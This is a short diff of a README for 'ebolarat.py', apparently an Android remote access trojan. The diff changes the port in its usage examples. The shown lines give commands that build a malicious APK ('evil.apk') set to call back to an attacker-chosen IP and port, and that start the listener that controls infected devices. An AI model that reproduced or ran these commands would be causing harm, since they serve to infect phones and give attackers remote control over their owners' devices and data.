@@ -110,10 +110,10 @@ In the sh shell there are some sub commands
 ## Examples
 
 * To build the apk using desired ip and port:
-```python3 ebolarat.py --build -i 192.169.x.x -p 8000 -o evil.apk```
+```python3 ebolarat.py --build -i 192.169.x.x -p 3389 -o evil.apk```
 
 * To get the interpreter:
-```python3 ebolarat.py --shell -i 0.0.0.0 -p 8000```
+```python3 ebolarat.py --shell -i 0.0.0.0 -p 3389```
 
 ## Interpreter Examples
 * Generating APK
